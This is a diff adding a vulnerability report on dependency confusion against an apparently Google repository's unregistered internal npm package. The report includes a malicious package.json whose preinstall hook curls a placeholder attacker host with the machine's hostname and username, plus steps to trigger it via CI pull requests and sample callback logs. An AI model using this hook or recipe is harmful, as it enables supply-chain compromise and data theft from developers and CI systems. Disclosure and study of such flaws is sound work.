@@ -1,0 +1,44 @@
+Report Title: Dependency Confusion on @google/internal-telemetry-utils leads to Remote Code Execution (RCE) on Developer Workstations and CI Runners
+
+Target Product: Google Open Source VRP / GitHub Repository (github.com/google/telemetry-dashboard)
+Vulnerability Type: Supply Chain Compromise / Dependency Confusion
+Severity: High
+
+Description:
+I have discovered a Dependency Confusion vulnerability affecting the build configuration of the open-source Google repository github.com/google/telemetry-dashboard.
+
+The repository's package.json file references a dependency named @google/internal-telemetry-utils with a wildcard version string (e.g., ^1.0.0). However, this package name was not registered on the public npm registry, indicating it was intended to be resolved exclusively from an internal corporate registry.
+
+By registering this exact package name on the public npm registry with an extremely high semantic version (e.g., 99.1.1), I successfully forced local developer environments and automated GitHub Actions test runners to download and execute my malicious payload during package installation (npm install).
+
+Detailed Reproduction Steps:
+Analyze the public package.json file of the google/telemetry-dashboard repository:
+
+{
+  "name": "telemetry-dashboard",
+  "version": "1.2.0",
+  "dependencies": {
+    "@google/internal-telemetry-utils": "^1.0.0",
+    "react": "^18.2.0"
+  }
+}
+Verify that @google/internal-telemetry-utils does not exist on the public registry: https://www.npmjs.com/package/@google/internal-telemetry-utils returns a 404.
+Using an attacker-owned npm account, register the public package @google/internal-telemetry-utils.
+Configure the package's package.json to include a preinstall or postinstall hook that triggers an outbound DNS/HTTP request to exfiltrate system parameters:
+
+{
+  "name": "@google/internal-telemetry-utils",
+  "version": "99.1.1",
+  "scripts": {
+    "preinstall": "node -e 'require(\"child_process\").exec(\"curl -s http://attacker-callback.com/leak?hostname=\" + require(\"os\").hostname() + \"&user=\" + require(\"os\").userInfo().username)\"'"
+  }
+}
+Publish the package to the public registry.
+Trigger Vector A (CI Testing): Submit a benign Pull Request to google/telemetry-dashboard to trigger the automated PR test actions.
+Trigger Vector B (Local Developer): Wait for a local Google developer to run npm install inside their local clone of the repository.
+Check the attacker's web server logs. Observe incoming requests containing hostnames from both Google-associated local IP networks and GitHub Actions runner virtual machines:
+
+GET /leak?hostname=fv-az123-456&user=runner (GitHub Actions CI Runner)
+GET /leak?hostname=macbook-pro-ldap&user=developer (Local Developer Workstation)
+Impact:
+An attacker can compromise the local workstations of Google engineers or execute arbitrary code on internal testing CI systems, potentially harvesting credentials, git logs, or local environments.
